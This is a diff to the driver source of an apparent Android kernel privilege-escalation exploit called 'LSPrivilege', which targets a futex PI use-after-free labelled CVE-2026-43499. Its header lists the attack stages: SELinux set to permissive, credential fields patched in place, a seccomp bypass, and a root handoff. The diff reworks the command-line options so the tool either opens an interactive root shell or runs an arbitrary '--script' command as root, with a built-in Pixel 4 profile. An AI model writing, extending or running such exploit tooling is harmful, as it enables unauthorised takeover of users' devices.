@@ -2,7 +2,7 @@
  * LSPrivilege — CVE-2026-43499 futex PI UAF exploit
  *
  * W1: SELinux permissive -> W2: patch cred fields in place -> W3: seccomp bypass ->
- * independent root shell: ksud late-load + module watch.
+ * root handoff: interactive shell or custom --script command.
  *
  * This translation unit is the thin adapter: parse, run the stage sequence and
  * map the outcome to the process exit code. Setup, attack primitives, victim
@@ -144,10 +144,6 @@ namespace {
         p.execution.w3_attempts = 6;
         p.execution.w3_settle_us = 50000;
         p.execution.handoff_pre_dispatch_settle_ms = 2000;
-        p.execution.handoff_module_poll_attempts = 30;
-        p.execution.handoff_module_poll_interval_ms = 100;
-        p.execution.handoff_enforce_poll_attempts = 200;
-        p.execution.handoff_enforce_poll_interval_ms = 100;
         return p;
     }
 } // namespace
@@ -169,10 +165,10 @@ int main(int argc, char **argv) {
         bool force_attack = false;
         bool status_record = false;
         bool builtin_pixel4 = false;
-        bool no_shell = false;
         bool file_logging = false;
         bool no_perf_chain = false;
-        const char *shell_domain = nullptr;
+        const char *shell_context = nullptr;
+        const char *script = nullptr;
         const char *prebuilt_path = nullptr;
         const char *dump_dir = nullptr;
         const char *manager_package = nullptr;
@@ -181,12 +177,12 @@ int main(int argc, char **argv) {
                 app_call = true;
             } else if (std::string_view(argv[i]) == "--pixel4") {
                 builtin_pixel4 = true;
-            } else if (std::string_view(argv[i]) == "--no-shell") {
-                no_shell = true;
+            } else if (std::string_view(argv[i]) == "--script" && i + 1 < argc) {
+                script = argv[++i];
             } else if (std::string_view(argv[i]) == "--log-file") {
                 file_logging = true;
-            } else if (std::string_view(argv[i]) == "--shell-domain" && i + 1 < argc) {
-                shell_domain = argv[++i];
+            } else if (std::string_view(argv[i]) == "--context" && i + 1 < argc) {
+                shell_context = argv[++i];
             } else if (std::string_view(argv[i]) == "--no-perf") {
                 no_perf_chain = true;
             } else if (std::string_view(argv[i]) == "--force-attack") {
@@ -201,7 +197,7 @@ int main(int argc, char **argv) {
                 manager_package = argv[++i];
             } else {
                 pr_error("usage: %s [--pixel4 | --lsprivilege-app-call | --load-prebuilt-profile <bin>]"
-                " [--no-shell] [--shell-domain <context>] [--log-file] [--no-perf]"
+                " [--script <command>] [--context <context>] [--log-file] [--no-perf]"
                 " [--dump-kernel-log <dir>] [--manager-package <pkg>]"
                 " [--force-attack] [--enable-status-record]\n", argv[0]);
                 return 1;
@@ -218,10 +214,6 @@ int main(int argc, char **argv) {
         }
         if (status_record && !app_call) {
             pr_error("--enable-status-record requires --lsprivilege-app-call\n");
-            return 1;
-        }
-        if (no_shell && shell_domain != nullptr) {
-            pr_error("--shell-domain cannot be combined with --no-shell\n");
             return 1;
         }
         support::run_state::configure(status_record);
@@ -254,10 +246,11 @@ int main(int argc, char **argv) {
         }
 
         auto &session = session::g_exploit_session;
-        session.runtime.interactive_shell = !no_shell;
         session.runtime.file_logging = file_logging;
+        session.runtime.script_mode = script != nullptr;
+        if (script != nullptr) session.runtime.script = script;
         session.runtime.no_perf_chain = no_perf_chain;
-        if (shell_domain != nullptr) session.runtime.shell_domain = shell_domain;
+        if (shell_context != nullptr) session.runtime.shell_context = shell_context;
         if (manager_package != nullptr) session.runtime.manager_package = manager_package;
         /* The component selection comes from the wire; the route field is the
          * fallback when a middleware id was not carried. */
